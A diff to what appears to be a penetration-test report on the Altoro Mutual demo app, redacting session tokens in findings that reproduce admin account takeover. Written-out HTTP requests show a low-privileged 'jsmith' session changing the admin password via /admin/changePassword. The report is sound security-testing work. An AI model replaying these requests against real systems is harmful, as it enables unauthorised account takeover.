@@ -2510,13 +2510,13 @@ An authenticated session was created by logging in as `admin` with the original 
 
 **Step 2 — Change the password from a separate session**
 
-Using a different authenticated session (`JSESSIONID=66B44B9130FEC6CA85667DBD8273957C`), the account password was changed:
+Using a different authenticated session (`JSESSIONID=[REDACTED]`), the account password was changed:
 
 ```http
 POST /altoromutual/admin/changePassword HTTP/1.1
 Host: 127.0.0.1:8082
 Content-Type: application/x-www-form-urlencoded
-Cookie: JSESSIONID=66B44B9130FEC6CA85667DBD8273957C; AltoroAccounts=...
+Cookie: JSESSIONID=[REDACTED]; AltoroAccounts=...
 
 username=admin&password1=123456&password2=123456&change=Change+Password
 ```
@@ -2582,7 +2582,7 @@ This allows full takeover of the administrator account: a low-privileged user ca
 
 **Step 1 — Authenticate as a low-privileged user**
 
-Logged in as `jsmith` (a non-administrative account) and obtained the session token `JSESSIONID=B213D914C6073BAF3C5A5BC65B5BF6FA`.
+Logged in as `jsmith` (a non-administrative account) and obtained the session token `JSESSIONID=[REDACTED]`.
 
 **Step 2 — Change the admin password using the low-privileged session**
 
@@ -2591,7 +2591,7 @@ POST /altoromutual/admin/changePassword HTTP/1.1
 Host: 127.0.0.1:8082
 Content-Type: application/x-www-form-urlencoded
 Referer: http://127.0.0.1:8082/altoromutual/admin/admin.jsp
-Cookie: JSESSIONID=B213D914C6073BAF3C5A5BC65B5BF6FA; AltoroAccounts=
+Cookie: JSESSIONID=[REDACTED]; AltoroAccounts=
 
 username=admin&password1=1234&password2=1234&change=Change+Password
 ```
@@ -2610,7 +2610,7 @@ The `302` redirect to `admin.jsp` indicates the password-change operation was ac
 
 Logged out and successfully authenticated as `admin` using the attacker-chosen password (`1234`), confirming full control of the administrator account.
 
-> **Verification note:** This finding requires two supporting artifacts to be conclusive: (1) evidence that session `B213D914...` was authenticated as a non-administrative user (e.g. the login response for `jsmith`), and (2) the successful `admin` login with the new password from Step 3. Without both, the request alone does not distinguish a privilege-escalation from an administrator changing their own password.
+> **Verification note:** This finding requires two supporting artifacts to be conclusive: (1) evidence that session `[REDACTED]` was authenticated as a non-administrative user (e.g. the login response for `jsmith`), and (2) the successful `admin` login with the new password from Step 3. Without both, the request alone does not distinguish a privilege-escalation from an administrator changing their own password.
 
 #### Impact
 
